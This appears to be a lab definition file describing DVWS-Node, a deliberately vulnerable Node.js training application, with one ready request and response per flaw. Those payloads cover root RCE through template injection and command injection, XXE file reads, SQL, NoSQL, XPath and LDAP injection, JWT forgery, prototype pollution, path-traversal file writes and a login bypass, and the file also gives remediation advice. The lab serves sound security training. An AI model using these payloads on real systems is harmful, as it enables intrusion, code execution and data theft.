@@ -1,0 +1,513 @@
+id: vt-dvws-node
+
+info:
+  name: "DVWS-Node - Damn Vulnerable Web Services"
+  author: mirackayikci
+  description: |
+    A deliberately vulnerable Node.js application by snoopysecurity that serves the same
+    accounts and notes over REST, SOAP, XML-RPC, GraphQL and a WebSocket, so the same data can
+    be reached through whichever protocol checks the least. Its CHALLENGES.md lists 59
+    exercises; the ones worth the lab are the protocol-specific flaws that browser-centric
+    labs leave out - a SOAP endpoint that resolves external entities, XML-RPC as a blind SSRF
+    gadget, GraphQL batching and alias amplification, a WebSocket upgrade with no Origin
+    check, and a legacy login route that issues a token without verifying the password.
+    Accounts live in MongoDB and passphrases in MySQL, so stored attacks survive a restart.
+  type: Lab
+  difficulty: Medium
+  targets:
+    - nodejs
+    - express
+    - mongodb
+    - mysql
+    - graphql
+    - soap
+    - xml-rpc
+    - websocket
+  tags:
+    - auth-bypass
+    - sqli
+    - nosqli
+    - command-injection
+    - ssti
+    - xxe
+    - ssrf
+    - xpath-injection
+    - ldap-injection
+    - jwt
+    - graphql
+    - websocket
+    - cswsh
+    - prototype-pollution
+    - file-write
+    - deserialization
+    - business-logic
+    - api
+    - nodejs
+  references:
+    - https://vulnerabletarget.com/VT-dvws-node
+    - https://github.com/snoopysecurity/dvws-node
+    - https://github.com/snoopysecurity/dvws-node/blob/master/CHALLENGES.md
+
+vulnerabilities:
+  - id: legacy_login_password_bypass
+    name: "Account takeover through the legacy login route"
+    description: |
+      /api/v1/login looks the account up and issues a token without ever comparing the
+      password, so any existing username is taken over with any value. The token carries that
+      account's real permissions, so admin returns user:admin. An unknown username answers 404,
+      which also enumerates accounts. The route is deliberately left out of the OpenAPI
+      document, so it is only found by guessing the older API version.
+    endpoint: /api/v1/login
+    method: POST
+    param: username
+    request: |
+      POST /api/v1/login HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: application/json
+
+      {"username":"admin","password":"anything"}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9..."}
+  - id: ssti_greeter_new_function
+    name: "Unauthenticated RCE through template compilation in /api/v2/greeter"
+    description: |
+      The name parameter is pasted into a template literal and compiled with
+      new Function("return `Hello ${name}`;"), so any expression in it runs. No token is
+      needed and the process is root, which makes this the shortest path to code execution.
+    endpoint: /api/v2/greeter
+    method: GET
+    param: name
+    request: |
+      GET /api/v2/greeter?name=$%7Bprocess.mainModule.require(%22child_process%22).execSync(%22id%22)%7D HTTP/1.1
+      Host: {{Hostname}}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: text/plain; charset=utf-8
+
+      Hello uid=0(root) gid=0(root) groups=0(root)
+  - id: command_injection_sysinfo
+    name: "OS command injection in /api/v2/sysinfo"
+    description: |
+      The command path segment is concatenated into "<command> -a" and run with
+      child_process.exec, so a semicolon runs a second command as root. Express does not match
+      a slash inside the segment, so payloads have to avoid paths - use id, or build the path
+      with ${IFS} and base64.
+    endpoint: /api/v2/sysinfo/{command}
+    method: GET
+    param: command
+    request: |
+      GET /api/v2/sysinfo/uname;id HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      "Hostname: Linux\nuid=0(root) gid=0(root) groups=0(root)\n"
+  - id: xxe_soap_user_service
+    name: "XXE file read through the SOAP user service"
+    description: |
+      The SOAP service at /dvwsuserservice resolves external entities before parsing, so a
+      DOCTYPE with a file:// entity is expanded and echoed back in the username field of the
+      response. The WSDL is published at /dvwsuserservice?wsdl.
+    endpoint: /dvwsuserservice
+    method: POST
+    param: username
+    request: |
+      POST /dvwsuserservice HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: text/xml
+
+      <?xml version="1.0" encoding="UTF-8"?>
+      <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/">
+        <soapenv:Body><username>&xxe;</username></soapenv:Body>
+      </soapenv:Envelope>
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: text/xml
+
+      <username xsi:type="xsd:string">root:x:0:0:root:/root:/bin/bash
+  - id: blind_ssrf_xmlrpc_checkuptime
+    name: "Blind SSRF through the XML-RPC dvws.CheckUptime method"
+    description: |
+      dvws.CheckUptime passes its first parameter straight to needle.get, so the server fetches
+      any URL, including names that only resolve inside the compose network. The response body
+      is never returned - only "Checking uptime for: <url>" - so this is blind; a 200 is
+      recorded in the container log. system.listMethods advertises the method.
+    endpoint: /xmlrpc
+    method: POST
+    param: methodCall
+    request: |
+      POST /xmlrpc HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: text/xml
+
+      <?xml version="1.0"?>
+      <methodCall><methodName>dvws.CheckUptime</methodName>
+        <params><param><value><string>http://mongo:27017/</string></value></param></params>
+      </methodCall>
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: text/xml
+
+      <value><string>Checking uptime for: http://mongo:27017/</string></value>
+  - id: sqli_passphrase
+    name: "SQL injection in the passphrase lookup"
+    description: |
+      The username path segment is concatenated into a raw SELECT against MySQL, so a quote
+      breaks out of the comparison and returns every stored passphrase. The container log
+      prints the built query, which makes the injection easy to confirm.
+    endpoint: /api/v2/passphrase/{username}
+    method: GET
+    param: username
+    request: |
+      GET /api/v2/passphrase/'%20OR%20'1'%3D'1 HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      [{"passphrase":"5f4dcc3b5aa765d61d8327deb882cf99","reminder":"default"}]
+  - id: nosqli_notesearch_where
+    name: "NoSQL injection in the note search $where clause"
+    description: |
+      The search value is interpolated into a MongoDB $where JavaScript expression that also
+      pins type to public, so breaking out of the string returns notes of every type, including
+      other accounts' secret notes.
+    endpoint: /api/v2/notesearch
+    method: POST
+    param: search
+    request: |
+      POST /api/v2/notesearch HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+      Content-Type: application/json
+
+      {"search":"' || '1'=='1"}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      [{"name":"secret-note","body":"PRIVATE-SECRET-42","type":["secret"],"user":"admin"}]
+  - id: jwt_kid_path_traversal
+    name: "JWT forgery through a kid read off the filesystem"
+    description: |
+      When a token carries a kid, the verifier resolves it under /opt/dvws/keys and uses the
+      file it finds as Base64 key material. The directory does not exist, so the kid has to
+      traverse out of it; pointing at an empty file such as /dev/null makes the code fall back
+      to Buffer.from("AA==","base64"), a single zero byte, and a token signed with that key is
+      accepted. The shared secret is never needed.
+    endpoint: /api/v2/users
+    method: GET
+    param: kid
+    request: |
+      GET /api/v2/users HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer <HS256 token, header kid=../../../dev/null, key 0x00>
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"status":200,"result":[{"username":"admin","password":"$2b$10$...","admin":true}]}
+  - id: jwt_jku_untrusted_key_source
+    name: "JWT forgery through a token-supplied JKU"
+    description: |
+      A token that carries both jku and kid makes the verifier fetch that URL, pick the
+      matching JWK and verify with RS256 against it, so an attacker signs with their own
+      private key. Only http and https are allowed, which the upload flaw below satisfies: an
+      attacker-supplied JWK set uploaded to public/uploads is served from the application's own
+      origin, so jku can point at http://127.0.0.1/uploads/<user>/jwks.json.
+    endpoint: /api/v2/admin/logs
+    method: GET
+    param: jku
+    request: |
+      GET /api/v2/admin/logs HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer <RS256 token, header jku=http://127.0.0.1/uploads/admin/jwks.json, kid=pwn>
+    response: |
+      HTTP/1.1 200 OK
+
+      [2026-12-17T20:12:28.490Z] Login attempt from IP:172.18.0.1 User:admin
+  - id: cswsh_notifications
+    name: "WebSocket upgrade with no Origin check"
+    description: |
+      The /ws/notifications upgrade verifies the auth_token cookie but never looks at
+      request.headers.origin, so a handshake sent with any Origin, including null, is accepted
+      and the victim's notification snapshot is pushed to it. The signature is still checked,
+      so a tampered token is refused. In a real browser the login cookie is SameSite=Lax, which
+      keeps it off a cross-site handshake - the missing control is server-side.
+    endpoint: /ws/notifications
+    method: GET
+    param: Origin
+    request: |
+      GET /ws/notifications HTTP/1.1
+      Host: {{Hostname}}
+      Upgrade: websocket
+      Connection: Upgrade
+      Origin: http://evil.example
+      Cookie: auth_token={{token}}
+      Sec-WebSocket-Version: 13
+      Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+    response: |
+      HTTP/1.1 101 Switching Protocols
+
+      {"type":"snapshot","notifications":[{"username":"admin","message":"..."}]}
+  - id: prototype_pollution_upload_policy
+    name: "Prototype pollution that unlocks the upload allow-list"
+    description: |
+      The metadata field is merged into an object with a recursive merge that walks __proto__,
+      so allowedExtension is written onto Object.prototype with defineProperty. The upload
+      handler reads that inherited value when choosing its allow-list, so any extension is
+      accepted and the file is written under public/uploads, which express.static serves - an
+      uploaded .html runs on the application's own origin. The pollution survives for the life
+      of the process and breaks later uploads until it is overwritten, so the plural
+      allowedExtensions takes priority once it has been set.
+    endpoint: /api/upload
+    method: POST
+    param: metadata
+    request: |
+      POST /api/upload HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+      Content-Type: multipart/form-data; boundary=X
+
+      --X
+      Content-Disposition: form-data; name="metadata"
+
+      {"__proto__": {"allowedExtension": ".html"}}
+      --X
+      Content-Disposition: form-data; name="file"; filename="test.html"
+
+      <h1>pwn</h1>
+      --X--
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"status":"uploaded","filename":"test.html","extension":".html","allowedExtensions":[".html"]}
+  - id: graphql_arbitrary_file_write
+    name: "Arbitrary file write through the updateUserUploadFile mutation"
+    description: |
+      The mutation joins filePath onto public/uploads/<user>/ with no check for ../, so it
+      writes anywhere the process can reach. Two levels up lands in the served webroot, which
+      turns into stored XSS on the application's origin; further up leaves the application
+      entirely.
+    endpoint: /graphql
+    method: POST
+    param: filePath
+    request: |
+      POST /graphql HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+      Content-Type: application/json
+
+      {"query":"mutation{updateUserUploadFile(filePath:\"../../pwned.html\",fileContent:\"<h1>x</h1>\"){filePath}}"}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"data":{"updateUserUploadFile":{"filePath":".../public/uploads/admin/../../pwned.html"}}}
+  - id: graphql_introspection_and_login_leak
+    name: "Unauthenticated GraphQL introspection and password hash disclosure"
+    description: |
+      Introspection is open without a token and the User type exposes password and token
+      fields, so the schema hands an attacker the whole surface. The userLogin mutation returns
+      the stored bcrypt hash next to the token for anyone who already has valid credentials.
+      Errors are returned with full stack traces, which leak absolute paths and line numbers.
+    endpoint: /graphql
+    method: POST
+    param: query
+    request: |
+      POST /graphql HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: application/json
+
+      {"query":"mutation{userLogin(username:\"admin\",password:\"letmein\"){username admin password token}}"}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"data":{"userLogin":{"username":"admin","admin":true,"password":"$2b$10$urZNbr...","token":"eyJ..."}}}
+  - id: graphql_batching_and_alias_amplification
+    name: "GraphQL batching and alias amplification defeat per-request limits"
+    description: |
+      The endpoint accepts an array of operations, so many login attempts ride in one HTTP
+      request and any per-request throttle is bypassed - the entry with the right password
+      still returns its token. A single document may also alias the same resolver any number of
+      times; fifty aliases all execute, with no depth, complexity or alias budget.
+    endpoint: /graphql
+    method: POST
+    param: query
+    request: |
+      POST /graphql HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: application/json
+
+      [{"query":"mutation{userLogin(username:\"admin\",password:\"wrong1\"){token}}"},
+       {"query":"mutation{userLogin(username:\"admin\",password:\"letmein\"){token}}"}]
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      [{"errors":[{"message":"Authentication error"}],"data":{"userLogin":null}},
+       {"data":{"userLogin":{"token":"eyJ..."}}}]
+  - id: unsafe_yaml_supplier_import
+    name: "RCE through an executable tag in the YAML supplier import"
+    description: |
+      The supplier importer loads YAML with a schema that keeps a custom !js/function tag,
+      whose constructor is new Function(...). A postImport hook written with that tag is built
+      and invoked during the import, before the orders are saved, so the uploaded document runs
+      code in the container.
+    endpoint: /api/v2/integrations/supplier-orders/import
+    method: POST
+    param: file
+    request: |
+      POST /api/v2/integrations/supplier-orders/import HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+      Content-Type: multipart/form-data; boundary=X
+
+      --X
+      Content-Disposition: form-data; name="file"; filename="orders.yaml"
+
+      supplier: Northstar Components
+      orders:
+        - sku: BRG-104
+          itemName: Bearing assembly
+          quantity: 12
+          unitPrice: 4.5
+      postImport: !js/function "require('fs').writeFileSync('/tmp/marker','executed')"
+      --X--
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"imported":1,"supplier":"Northstar Components","orders":[{"itemId":"BRG-104","creditChange":-54}]}
+  - id: xpath_injection_release
+    name: "XPath injection in the release lookup"
+    description: |
+      The release path segment is interpolated into an XPath expression, so a quote widens the
+      selection to the whole document. That returns nodes the endpoint never means to publish,
+      including the resource store promotion code and its credit value.
+    endpoint: /api/v2/release/{release}
+    method: GET
+    param: release
+    request: |
+      GET /api/v2/release/'%20or%20'1'%3D'1 HTTP/1.1
+      Host: {{Hostname}}
+    response: |
+      HTTP/1.1 200 OK
+
+      <release>0.0.1</release>,<resourceStore><promotion><code>OPS-AUTUMN-2026-125</code>
+      <credits>125</credits></promotion></resourceStore>
+  - id: ldap_injection_user_search
+    name: "LDAP injection in the directory search"
+    description: |
+      The user parameter is placed into an LDAP filter unescaped, so a bare wildcard matches
+      every account and returns names, e-mail addresses, postal addresses and permissions. The
+      response echoes the built filter, which makes the injection point obvious.
+    endpoint: /api/v2/users/ldap-search
+    method: GET
+    param: user
+    request: |
+      GET /api/v2/users/ldap-search?user=* HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"filter":"(&(objectClass=account)(|(uid=*)(cn=directory-service)))",
+       "results":[{"username":"admin","email":"admin@dvws.local","homeAddress":"1 Example Lane"}]}
+  - id: resource_store_negative_quantity
+    name: "Credit balance increased with a negative order quantity"
+    description: |
+      The resource store multiplies a fixed catalogue price by a client-supplied quantity and
+      accepts signed integers, so a negative quantity produces a positive creditChange and
+      raises the wallet balance. The order is stored in the account's history as if it were a
+      purchase. The lab tracks no item ownership, so this moves the ledger rather than handing
+      out a service.
+    endpoint: /api/v2/resource-store/orders
+    method: POST
+    param: quantity
+    request: |
+      POST /api/v2/resource-store/orders HTTP/1.1
+      Host: {{Hostname}}
+      Authorization: Bearer {{token}}
+      Content-Type: application/json
+
+      {"itemId":"api-monitor","quantity":-1}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: application/json
+
+      {"order":{"itemId":"api-monitor","unitPrice":10,"quantity":-1,"creditChange":10},"balance":110}
+
+technical: |
+  Express 4 on Node 22 with Mongoose against MongoDB and Sequelize against MySQL. The same
+  Express instance publishes REST under /api, SOAP at /dvwsuserservice, XML-RPC at /xmlrpc,
+  GraphQL at /graphql, Swagger at /api-docs and the notification WebSocket at
+  /ws/notifications, so one published port reaches all five. A Svelte front end is built into
+  public/, which express.static serves - the same directory uploads are written into.
+
+  - JWT verification picks its key from the token: jku plus kid fetches a remote JWK set,
+    kid alone is resolved as a path under /opt/dvws/keys, and neither present falls back to
+    JWT_SECRET (the default is the string "access").
+  - scripts/seed-database.js reseeds on every start, so admin and test are recreated. Neither
+    database declares a volume, so vt stop discards everything written during a session;
+    restarting only the app container keeps it, because MongoDB and MySQL stay up. Verified:
+    a note written before vt stop is gone after the next vt start.
+  - The note type field is an enum of note, reminder, list, secret and public. "private" is
+    not valid, and a rejected note still answers 200 with the validator error in the body.
+
+  Verified against this build and NOT working as CHALLENGES.md describes:
+  - JWT alg none (#16): the fallback key is the non-empty JWT_SECRET, and jsonwebtoken 9
+    refuses none with a key present - "jwt signature is required". A kid or jku header forces
+    the algorithm list to HS256 or RS256, so none is unreachable on every path.
+  - The command injection example that reads /etc/passwd (#3): Express does not match a slash
+    inside :command, so the request 404s. Use a payload without a path.
+  - GraphQL sensitive data through userSearchByUsername and userFindbyId (#36): both project
+    only _id, username and admin, so password comes back null. The disclosure is real on the
+    userLogin mutation.
+  - Cross-site WebSocket hijacking in a browser (#43): the login cookie is SameSite=Lax, so a
+    cross-site handshake carries no credentials. The absent Origin check is genuine and is
+    shown with any WebSocket client.
+
+impact: |
+  An unauthenticated attacker takes over any account through the legacy login route, runs
+  commands as root through the greeter template, reads any file through the SOAP service, and
+  forges tokens for any user without the signing secret. With a token they write files into
+  the served webroot, reach services that are only addressable inside the compose network, and
+  read every account's password hash.
+
+remediation:
+  - "Verify the password on every login route, and retire old API versions instead of leaving them undocumented"
+  - "Never compile user input into a template or a function; interpolate it as data"
+  - "Use execFile with an argument list rather than passing a shell string to exec"
+  - "Disable DTD and external entity resolution in every XML parser, and cap entity expansion"
+  - "Restrict server-side fetches to an allow-list and never take the target from a request"
+  - "Use parameterized SQL queries and never build a $where expression from user input"
+  - "Pin JWT verification to one server-held key and one algorithm; ignore jku, kid and alg from the token"
+  - "Validate the Origin header on the WebSocket upgrade against an allow-list"
+  - "Skip __proto__, constructor and prototype when merging objects, and keep the upload policy server-side"
+  - "Resolve upload and write paths and reject any that leave the allowed directory"
+  - "Disable GraphQL introspection in production, keep password fields out of the schema, and cap query depth, complexity, aliases and batch size"
+  - "Load YAML with a safe schema that has no executable tags"
+  - "Escape LDAP filter input and parameterize XPath expressions"
+  - "Reject non-positive order quantities on the server and recompute every total from the catalogue"
+
+providers:
+  docker-compose:
+    path: "docker-compose.yaml"
+
+post-install:
+  - "Open http://localhost:8087 and sign in as admin / letmein (test / test is the low-privilege account)"
+  - "REST is under /api, SOAP at /dvwsuserservice (?wsdl for the contract), XML-RPC at /xmlrpc, GraphQL at /graphql, Swagger at /api-docs and the WebSocket at /ws/notifications"
+  - "Get a token with POST /api/v2/login, or skip the password entirely with POST /api/v1/login"
+  - "The upstream walkthrough for all 59 exercises is CHALLENGES.md in the project repository"
+  - "The first start builds the image from source and takes several minutes; vt stop removes the containers and the next start reseeds both databases"
